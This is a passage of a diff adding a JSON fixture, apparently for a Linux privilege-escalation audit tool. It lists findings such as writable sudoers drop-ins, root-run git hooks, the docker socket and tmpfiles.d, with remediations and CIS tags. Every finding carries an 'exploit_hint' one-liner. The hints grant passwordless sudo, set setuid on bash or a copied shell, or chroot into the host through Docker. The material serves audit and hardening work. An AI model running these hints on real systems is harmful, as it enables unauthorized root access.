+      "reason": "Unquoted tar wildcard in writable directory",
+      "exploit_hint": "touch '/var/backups/--checkpoint=1'",
+      "remediation": "Use './*' in tar command",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "source_file": "/etc/crontab",
+      "script_path": "/usr/local/bin/archive.sh",
+      "command": "tar czf /tmp/b.tgz *",
+      "vulnerable_cmd": "tar",
+      "working_dir": "/var/backups",
+      "risk_level": "Critical",
+      "is_writable_dir": true,
+      "reason": "Unquoted tar wildcard in writable directory",
+      "exploit_hint": "touch '/var/backups/--checkpoint=1'",
+      "remediation": "Use './*' in tar command",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "source_file": "/etc/crontab",
+      "script_path": "/usr/local/bin/archive.sh",
+      "command": "tar czf /tmp/b.tgz *",
+      "vulnerable_cmd": "tar",
+      "working_dir": "/var/backups",
+      "risk_level": "",
+      "is_writable_dir": true,
+      "reason": "Unquoted tar wildcard in writable directory",
+      "exploit_hint": "touch '/var/backups/--checkpoint=1'",
+      "remediation": "Use './*' in tar command",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "source_file": "/etc/crontab",
+      "script_path": "/usr/local/bin/archive.sh",
+      "command": "tar czf /tmp/b.tgz *",
+      "vulnerable_cmd": "tar",
+      "working_dir": "/var/backups",
+      "risk_level": "unknown",
+      "is_writable_dir": true,
+      "reason": "Unquoted tar wildcard in writable directory",
+      "exploit_hint": "touch '/var/backups/--checkpoint=1'",
+      "remediation": "Use './*' in tar command",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    }
+  ],
+  "python_hijack": [
+    {
+      "type": "WritableSysPath",
+      "path": "/usr/lib/python3/dist-packages",
+      "script_name": "/opt/cron.py",
+      "risk_level": "CRITICAL",
+      "reason": "Writable Python site-packages directory",
+      "exploit_hint": "echo 'import os' \u003e /usr/lib/python3/dist-packages/os_hijack.py",
+      "remediation": "chmod 0755 /usr/lib/python3/dist-packages",
+      "compliance_tag": "CIS-6.2.6",
+      "is_dangerous": true
+    },
+    {
+      "type": "WritableSysPath",
+      "path": "/usr/lib/python3/dist-packages",
+      "script_name": "/opt/cron.py",
+      "risk_level": "high",
+      "reason": "Writable Python site-packages directory",
+      "exploit_hint": "echo 'import os' \u003e /usr/lib/python3/dist-packages/os_hijack.py",
+      "remediation": "chmod 0755 /usr/lib/python3/dist-packages",
+      "compliance_tag": "CIS-6.2.6",
+      "is_dangerous": true
+    },
+    {
+      "type": "WritableSysPath",
+      "path": "/usr/lib/python3/dist-packages",
+      "script_name": "/opt/cron.py",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable Python site-packages directory",
+      "exploit_hint": "echo 'import os' \u003e /usr/lib/python3/dist-packages/os_hijack.py",
+      "remediation": "chmod 0755 /usr/lib/python3/dist-packages",
+      "compliance_tag": "CIS-6.2.6",
+      "is_dangerous": true
+    },
+    {
+      "type": "WritableSysPath",
+      "path": "/usr/lib/python3/dist-packages",
+      "script_name": "/opt/cron.py",
+      "risk_level": "Critical",
+      "reason": "Writable Python site-packages directory",
+      "exploit_hint": "echo 'import os' \u003e /usr/lib/python3/dist-packages/os_hijack.py",
+      "remediation": "chmod 0755 /usr/lib/python3/dist-packages",
+      "compliance_tag": "CIS-6.2.6",
+      "is_dangerous": true
+    },
+    {
+      "type": "WritableSysPath",
+      "path": "/usr/lib/python3/dist-packages",
+      "script_name": "/opt/cron.py",
+      "risk_level": "",
+      "reason": "Writable Python site-packages directory",
+      "exploit_hint": "echo 'import os' \u003e /usr/lib/python3/dist-packages/os_hijack.py",
+      "remediation": "chmod 0755 /usr/lib/python3/dist-packages",
+      "compliance_tag": "CIS-6.2.6",
+      "is_dangerous": true
+    },
+    {
+      "type": "WritableSysPath",
+      "path": "/usr/lib/python3/dist-packages",
+      "script_name": "/opt/cron.py",
+      "risk_level": "unknown",
+      "reason": "Writable Python site-packages directory",
+      "exploit_hint": "echo 'import os' \u003e /usr/lib/python3/dist-packages/os_hijack.py",
+      "remediation": "chmod 0755 /usr/lib/python3/dist-packages",
+      "compliance_tag": "CIS-6.2.6",
+      "is_dangerous": true
+    }
+  ],
+  "sudoers_dropin": [
+    {
+      "path": "/etc/sudoers.d/90-cloud-init-users",
+      "risk_level": "CRITICAL",
+      "reason": "Writable sudoers drop-in file",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/sudoers.d/90-cloud-init-users",
+      "remediation": "chmod 0440 /etc/sudoers.d/90-cloud-init-users",
+      "compliance_tag": "CIS-5.3.2",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/sudoers.d/90-cloud-init-users",
+      "risk_level": "high",
+      "reason": "Writable sudoers drop-in file",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/sudoers.d/90-cloud-init-users",
+      "remediation": "chmod 0440 /etc/sudoers.d/90-cloud-init-users",
+      "compliance_tag": "CIS-5.3.2",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/sudoers.d/90-cloud-init-users",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable sudoers drop-in file",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/sudoers.d/90-cloud-init-users",
+      "remediation": "chmod 0440 /etc/sudoers.d/90-cloud-init-users",
+      "compliance_tag": "CIS-5.3.2",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/sudoers.d/90-cloud-init-users",
+      "risk_level": "Critical",
+      "reason": "Writable sudoers drop-in file",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/sudoers.d/90-cloud-init-users",
+      "remediation": "chmod 0440 /etc/sudoers.d/90-cloud-init-users",
+      "compliance_tag": "CIS-5.3.2",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/sudoers.d/90-cloud-init-users",
+      "risk_level": "",
+      "reason": "Writable sudoers drop-in file",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/sudoers.d/90-cloud-init-users",
+      "remediation": "chmod 0440 /etc/sudoers.d/90-cloud-init-users",
+      "compliance_tag": "CIS-5.3.2",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/sudoers.d/90-cloud-init-users",
+      "risk_level": "unknown",
+      "reason": "Writable sudoers drop-in file",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/sudoers.d/90-cloud-init-users",
+      "remediation": "chmod 0440 /etc/sudoers.d/90-cloud-init-users",
+      "compliance_tag": "CIS-5.3.2",
+      "is_dangerous": true
+    }
+  ],
+  "shell_rc": [
+    {
+      "path": "/root/.bashrc",
+      "risk_level": "CRITICAL",
+      "reason": "Root .bashrc sources writable /opt/env.sh",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/env.sh",
+      "remediation": "chmod 0644 /opt/env.sh",
+      "compliance_tag": "CIS-6.2.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/root/.bashrc",
+      "risk_level": "high",
+      "reason": "Root .bashrc sources writable /opt/env.sh",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/env.sh",
+      "remediation": "chmod 0644 /opt/env.sh",
+      "compliance_tag": "CIS-6.2.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/root/.bashrc",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Root .bashrc sources writable /opt/env.sh",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/env.sh",
+      "remediation": "chmod 0644 /opt/env.sh",
+      "compliance_tag": "CIS-6.2.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/root/.bashrc",
+      "risk_level": "Critical",
+      "reason": "Root .bashrc sources writable /opt/env.sh",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/env.sh",
+      "remediation": "chmod 0644 /opt/env.sh",
+      "compliance_tag": "CIS-6.2.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/root/.bashrc",
+      "risk_level": "",
+      "reason": "Root .bashrc sources writable /opt/env.sh",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/env.sh",
+      "remediation": "chmod 0644 /opt/env.sh",
+      "compliance_tag": "CIS-6.2.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/root/.bashrc",
+      "risk_level": "unknown",
+      "reason": "Root .bashrc sources writable /opt/env.sh",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/env.sh",
+      "remediation": "chmod 0644 /opt/env.sh",
+      "compliance_tag": "CIS-6.2.8",
+      "is_dangerous": true
+    }
+  ],
+  "at_jobs": [
+    {
+      "path": "/var/spool/cron/atjobs/a0000101",
+      "risk_level": "CRITICAL",
+      "reason": "Writable at daemon job script owned by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /var/spool/cron/atjobs/a0000101",
+      "remediation": "chmod 0700 /var/spool/cron/atjobs",
+      "compliance_tag": "CIS-5.1.7",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/spool/cron/atjobs/a0000101",
+      "risk_level": "high",
+      "reason": "Writable at daemon job script owned by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /var/spool/cron/atjobs/a0000101",
+      "remediation": "chmod 0700 /var/spool/cron/atjobs",
+      "compliance_tag": "CIS-5.1.7",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/spool/cron/atjobs/a0000101",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable at daemon job script owned by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /var/spool/cron/atjobs/a0000101",
+      "remediation": "chmod 0700 /var/spool/cron/atjobs",
+      "compliance_tag": "CIS-5.1.7",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/spool/cron/atjobs/a0000101",
+      "risk_level": "Critical",
+      "reason": "Writable at daemon job script owned by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /var/spool/cron/atjobs/a0000101",
+      "remediation": "chmod 0700 /var/spool/cron/atjobs",
+      "compliance_tag": "CIS-5.1.7",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/spool/cron/atjobs/a0000101",
+      "risk_level": "",
+      "reason": "Writable at daemon job script owned by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /var/spool/cron/atjobs/a0000101",
+      "remediation": "chmod 0700 /var/spool/cron/atjobs",
+      "compliance_tag": "CIS-5.1.7",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/spool/cron/atjobs/a0000101",
+      "risk_level": "unknown",
+      "reason": "Writable at daemon job script owned by root",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /var/spool/cron/atjobs/a0000101",
+      "remediation": "chmod 0700 /var/spool/cron/atjobs",
+      "compliance_tag": "CIS-5.1.7",
+      "is_dangerous": true
+    }
+  ],
+  "fstab": [
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/shared",
+      "fs_type": "ext4",
+      "options": "users,exec,suid",
+      "risk_level": "HIGH",
+      "reason": "User-mountable filesystem allows SUID execution",
+      "exploit_hint": "mount /mnt/shared",
+      "remediation": "Add nosuid,noexec to /etc/fstab",
+      "compliance_tag": "CIS-1.1.15",
+      "is_dangerous": true
+    },
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/shared",
+      "fs_type": "ext4",
+      "options": "users,exec,suid",
+      "risk_level": "high",
+      "reason": "User-mountable filesystem allows SUID execution",
+      "exploit_hint": "mount /mnt/shared",
+      "remediation": "Add nosuid,noexec to /etc/fstab",
+      "compliance_tag": "CIS-1.1.15",
+      "is_dangerous": true
+    },
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/shared",
+      "fs_type": "ext4",
+      "options": "users,exec,suid",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "User-mountable filesystem allows SUID execution",
+      "exploit_hint": "mount /mnt/shared",
+      "remediation": "Add nosuid,noexec to /etc/fstab",
+      "compliance_tag": "CIS-1.1.15",
+      "is_dangerous": true
+    },
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/shared",
+      "fs_type": "ext4",
+      "options": "users,exec,suid",
+      "risk_level": "Critical",
+      "reason": "User-mountable filesystem allows SUID execution",
+      "exploit_hint": "mount /mnt/shared",
+      "remediation": "Add nosuid,noexec to /etc/fstab",
+      "compliance_tag": "CIS-1.1.15",
+      "is_dangerous": true
+    },
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/shared",
+      "fs_type": "ext4",
+      "options": "users,exec,suid",
+      "risk_level": "",
+      "reason": "User-mountable filesystem allows SUID execution",
+      "exploit_hint": "mount /mnt/shared",
+      "remediation": "Add nosuid,noexec to /etc/fstab",
+      "compliance_tag": "CIS-1.1.15",
+      "is_dangerous": true
+    },
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/shared",
+      "fs_type": "ext4",
+      "options": "users,exec,suid",
+      "risk_level": "unknown",
+      "reason": "User-mountable filesystem allows SUID execution",
+      "exploit_hint": "mount /mnt/shared",
+      "remediation": "Add nosuid,noexec to /etc/fstab",
+      "compliance_tag": "CIS-1.1.15",
+      "is_dangerous": true
+    }
+  ],
+  "snap_audit": [
+    {
+      "path": "/usr/lib/snapd/snap-confine",
+      "binary": "snap-confine",
+      "version": "2.54.2",
+      "risk_level": "CRITICAL",
+      "reason": "SUID snap-confine vulnerable to CVE-2021-44731",
+      "cve": "CVE-2021-44731",
+      "exploit_hint": "oh-my-oh-snap",
+      "remediation": "Upgrade snapd \u003e= 2.54.3",
+      "compliance_tag": "CIS-1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/lib/snapd/snap-confine",
+      "binary": "snap-confine",
+      "version": "2.54.2",
+      "risk_level": "high",
+      "reason": "SUID snap-confine vulnerable to CVE-2021-44731",
+      "cve": "CVE-2021-44731",
+      "exploit_hint": "oh-my-oh-snap",
+      "remediation": "Upgrade snapd \u003e= 2.54.3",
+      "compliance_tag": "CIS-1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/lib/snapd/snap-confine",
+      "binary": "snap-confine",
+      "version": "2.54.2",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "SUID snap-confine vulnerable to CVE-2021-44731",
+      "cve": "CVE-2021-44731",
+      "exploit_hint": "oh-my-oh-snap",
+      "remediation": "Upgrade snapd \u003e= 2.54.3",
+      "compliance_tag": "CIS-1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/lib/snapd/snap-confine",
+      "binary": "snap-confine",
+      "version": "2.54.2",
+      "risk_level": "Critical",
+      "reason": "SUID snap-confine vulnerable to CVE-2021-44731",
+      "cve": "CVE-2021-44731",
+      "exploit_hint": "oh-my-oh-snap",
+      "remediation": "Upgrade snapd \u003e= 2.54.3",
+      "compliance_tag": "CIS-1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/lib/snapd/snap-confine",
+      "binary": "snap-confine",
+      "version": "2.54.2",
+      "risk_level": "",
+      "reason": "SUID snap-confine vulnerable to CVE-2021-44731",
+      "cve": "CVE-2021-44731",
+      "exploit_hint": "oh-my-oh-snap",
+      "remediation": "Upgrade snapd \u003e= 2.54.3",
+      "compliance_tag": "CIS-1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/usr/lib/snapd/snap-confine",
+      "binary": "snap-confine",
+      "version": "2.54.2",
+      "risk_level": "unknown",
+      "reason": "SUID snap-confine vulnerable to CVE-2021-44731",
+      "cve": "CVE-2021-44731",
+      "exploit_hint": "oh-my-oh-snap",
+      "remediation": "Upgrade snapd \u003e= 2.54.3",
+      "compliance_tag": "CIS-1.8",
+      "is_dangerous": true
+    }
+  ],
+  "git_hooks": [
+    {
+      "repo_path": "/opt/deploy/.git",
+      "hook_path": "/opt/deploy/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "CRITICAL",
+      "reason": "Writable Git hook in root-owned repository",
+      "exploit_hint": "echo '#!/bin/sh\ncp /bin/sh /tmp/sh \u0026\u0026 chmod +s /tmp/sh' \u003e /opt/deploy/.git/hooks/post-merge",
+      "remediation": "chmod 0755 /opt/deploy/.git/hooks",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "repo_path": "/opt/deploy/.git",
+      "hook_path": "/opt/deploy/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "high",
+      "reason": "Writable Git hook in root-owned repository",
+      "exploit_hint": "echo '#!/bin/sh\ncp /bin/sh /tmp/sh \u0026\u0026 chmod +s /tmp/sh' \u003e /opt/deploy/.git/hooks/post-merge",
+      "remediation": "chmod 0755 /opt/deploy/.git/hooks",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "repo_path": "/opt/deploy/.git",
+      "hook_path": "/opt/deploy/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable Git hook in root-owned repository",
+      "exploit_hint": "echo '#!/bin/sh\ncp /bin/sh /tmp/sh \u0026\u0026 chmod +s /tmp/sh' \u003e /opt/deploy/.git/hooks/post-merge",
+      "remediation": "chmod 0755 /opt/deploy/.git/hooks",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "repo_path": "/opt/deploy/.git",
+      "hook_path": "/opt/deploy/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "Critical",
+      "reason": "Writable Git hook in root-owned repository",
+      "exploit_hint": "echo '#!/bin/sh\ncp /bin/sh /tmp/sh \u0026\u0026 chmod +s /tmp/sh' \u003e /opt/deploy/.git/hooks/post-merge",
+      "remediation": "chmod 0755 /opt/deploy/.git/hooks",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "repo_path": "/opt/deploy/.git",
+      "hook_path": "/opt/deploy/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "",
+      "reason": "Writable Git hook in root-owned repository",
+      "exploit_hint": "echo '#!/bin/sh\ncp /bin/sh /tmp/sh \u0026\u0026 chmod +s /tmp/sh' \u003e /opt/deploy/.git/hooks/post-merge",
+      "remediation": "chmod 0755 /opt/deploy/.git/hooks",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    },
+    {
+      "repo_path": "/opt/deploy/.git",
+      "hook_path": "/opt/deploy/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "unknown",
+      "reason": "Writable Git hook in root-owned repository",
+      "exploit_hint": "echo '#!/bin/sh\ncp /bin/sh /tmp/sh \u0026\u0026 chmod +s /tmp/sh' \u003e /opt/deploy/.git/hooks/post-merge",
+      "remediation": "chmod 0755 /opt/deploy/.git/hooks",
+      "compliance_tag": "CIS-6.1.10",
+      "is_dangerous": true
+    }
+  ],
+  "xinetd": [
+    {
+      "config_file": "/etc/xinetd.d/backdoor",
+      "service_name": "backdoor",
+      "server_binary": "/usr/local/bin/srv",
+      "risk_level": "CRITICAL",
+      "reason": "Xinetd service executes writable server binary as root",
+      "exploit_hint": "cp /bin/sh /usr/local/bin/srv",
+      "remediation": "Disable service or chmod 0755 /usr/local/bin/srv",
+      "compliance_tag": "CIS-2.1.1",
+      "is_dangerous": true
+    },
+    {
+      "config_file": "/etc/xinetd.d/backdoor",
+      "service_name": "backdoor",
+      "server_binary": "/usr/local/bin/srv",
+      "risk_level": "high",
+      "reason": "Xinetd service executes writable server binary as root",
+      "exploit_hint": "cp /bin/sh /usr/local/bin/srv",
+      "remediation": "Disable service or chmod 0755 /usr/local/bin/srv",
+      "compliance_tag": "CIS-2.1.1",
+      "is_dangerous": true
+    },
+    {
+      "config_file": "/etc/xinetd.d/backdoor",
+      "service_name": "backdoor",
+      "server_binary": "/usr/local/bin/srv",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Xinetd service executes writable server binary as root",
+      "exploit_hint": "cp /bin/sh /usr/local/bin/srv",
+      "remediation": "Disable service or chmod 0755 /usr/local/bin/srv",
+      "compliance_tag": "CIS-2.1.1",
+      "is_dangerous": true
+    },
+    {
+      "config_file": "/etc/xinetd.d/backdoor",
+      "service_name": "backdoor",
+      "server_binary": "/usr/local/bin/srv",
+      "risk_level": "Critical",
+      "reason": "Xinetd service executes writable server binary as root",
+      "exploit_hint": "cp /bin/sh /usr/local/bin/srv",
+      "remediation": "Disable service or chmod 0755 /usr/local/bin/srv",
+      "compliance_tag": "CIS-2.1.1",
+      "is_dangerous": true
+    },
+    {
+      "config_file": "/etc/xinetd.d/backdoor",
+      "service_name": "backdoor",
+      "server_binary": "/usr/local/bin/srv",
+      "risk_level": "",
+      "reason": "Xinetd service executes writable server binary as root",
+      "exploit_hint": "cp /bin/sh /usr/local/bin/srv",
+      "remediation": "Disable service or chmod 0755 /usr/local/bin/srv",
+      "compliance_tag": "CIS-2.1.1",
+      "is_dangerous": true
+    },
+    {
+      "config_file": "/etc/xinetd.d/backdoor",
+      "service_name": "backdoor",
+      "server_binary": "/usr/local/bin/srv",
+      "risk_level": "unknown",
+      "reason": "Xinetd service executes writable server binary as root",
+      "exploit_hint": "cp /bin/sh /usr/local/bin/srv",
+      "remediation": "Disable service or chmod 0755 /usr/local/bin/srv",
+      "compliance_tag": "CIS-2.1.1",
+      "is_dangerous": true
+    }
+  ],
+  "docker_sockets": [
+    {
+      "path": "/var/run/docker.sock",
+      "type": "DockerDaemonSocket",
+      "socket_owner_uid": 0,
+      "socket_owner_gid": 999,
+      "risk_level": "CRITICAL",
+      "reason": "Writable Docker UNIX domain socket",
+      "exploit_hint": "docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh",
+      "remediation": "chmod 0660 /var/run/docker.sock",
+      "compliance_tag": "CIS-Docker-3.16",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/run/docker.sock",
+      "type": "DockerDaemonSocket",
+      "socket_owner_uid": 0,
+      "socket_owner_gid": 999,
+      "risk_level": "high",
+      "reason": "Writable Docker UNIX domain socket",
+      "exploit_hint": "docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh",
+      "remediation": "chmod 0660 /var/run/docker.sock",
+      "compliance_tag": "CIS-Docker-3.16",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/run/docker.sock",
+      "type": "DockerDaemonSocket",
+      "socket_owner_uid": 0,
+      "socket_owner_gid": 999,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable Docker UNIX domain socket",
+      "exploit_hint": "docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh",
+      "remediation": "chmod 0660 /var/run/docker.sock",
+      "compliance_tag": "CIS-Docker-3.16",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/run/docker.sock",
+      "type": "DockerDaemonSocket",
+      "socket_owner_uid": 0,
+      "socket_owner_gid": 999,
+      "risk_level": "Critical",
+      "reason": "Writable Docker UNIX domain socket",
+      "exploit_hint": "docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh",
+      "remediation": "chmod 0660 /var/run/docker.sock",
+      "compliance_tag": "CIS-Docker-3.16",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/run/docker.sock",
+      "type": "DockerDaemonSocket",
+      "socket_owner_uid": 0,
+      "socket_owner_gid": 999,
+      "risk_level": "",
+      "reason": "Writable Docker UNIX domain socket",
+      "exploit_hint": "docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh",
+      "remediation": "chmod 0660 /var/run/docker.sock",
+      "compliance_tag": "CIS-Docker-3.16",
+      "is_dangerous": true
+    },
+    {
+      "path": "/var/run/docker.sock",
+      "type": "DockerDaemonSocket",
+      "socket_owner_uid": 0,
+      "socket_owner_gid": 999,
+      "risk_level": "unknown",
+      "reason": "Writable Docker UNIX domain socket",
+      "exploit_hint": "docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh",
+      "remediation": "chmod 0660 /var/run/docker.sock",
+      "compliance_tag": "CIS-Docker-3.16",
+      "is_dangerous": true
+    }
+  ],
+  "tmpfiles_d": [
+    {
+      "path": "/etc/tmpfiles.d/app.conf",
+      "type": "WritableConfig",
+      "line_number": 3,
+      "directive": "Z",
+      "target": "/var/run/app",
+      "risk_level": "CRITICAL",
+      "reason": "Writable systemd-tmpfiles drop-in",
+      "exploit_hint": "echo 'f /etc/sudoers.d/pwn 0440 root root - ALL ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/tmpfiles.d/app.conf",
+      "remediation": "chmod 0644 /etc/tmpfiles.d/app.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/tmpfiles.d/app.conf",
+      "type": "WritableConfig",
+      "line_number": 3,
+      "directive": "Z",
+      "target": "/var/run/app",
+      "risk_level": "high",
+      "reason": "Writable systemd-tmpfiles drop-in",
+      "exploit_hint": "echo 'f /etc/sudoers.d/pwn 0440 root root - ALL ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/tmpfiles.d/app.conf",
+      "remediation": "chmod 0644 /etc/tmpfiles.d/app.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/tmpfiles.d/app.conf",
+      "type": "WritableConfig",
+      "line_number": 3,
+      "directive": "Z",
+      "target": "/var/run/app",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable systemd-tmpfiles drop-in",
+      "exploit_hint": "echo 'f /etc/sudoers.d/pwn 0440 root root - ALL ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/tmpfiles.d/app.conf",
+      "remediation": "chmod 0644 /etc/tmpfiles.d/app.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/tmpfiles.d/app.conf",
+      "type": "WritableConfig",
+      "line_number": 3,
+      "directive": "Z",
+      "target": "/var/run/app",
+      "risk_level": "Critical",
+      "reason": "Writable systemd-tmpfiles drop-in",
+      "exploit_hint": "echo 'f /etc/sudoers.d/pwn 0440 root root - ALL ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/tmpfiles.d/app.conf",
+      "remediation": "chmod 0644 /etc/tmpfiles.d/app.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/tmpfiles.d/app.conf",
+      "type": "WritableConfig",
+      "line_number": 3,
+      "directive": "Z",
+      "target": "/var/run/app",
+      "risk_level": "",
+      "reason": "Writable systemd-tmpfiles drop-in",
+      "exploit_hint": "echo 'f /etc/sudoers.d/pwn 0440 root root - ALL ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/tmpfiles.d/app.conf",
+      "remediation": "chmod 0644 /etc/tmpfiles.d/app.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/tmpfiles.d/app.conf",
+      "type": "WritableConfig",
+      "line_number": 3,
+      "directive": "Z",
+      "target": "/var/run/app",
+      "risk_level": "unknown",
+      "reason": "Writable systemd-tmpfiles drop-in",
+      "exploit_hint": "echo 'f /etc/sudoers.d/pwn 0440 root root - ALL ALL=(ALL) NOPASSWD:ALL' \u003e\u003e /etc/tmpfiles.d/app.conf",
+      "remediation": "chmod 0644 /etc/tmpfiles.d/app.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    }
+  ]
+}
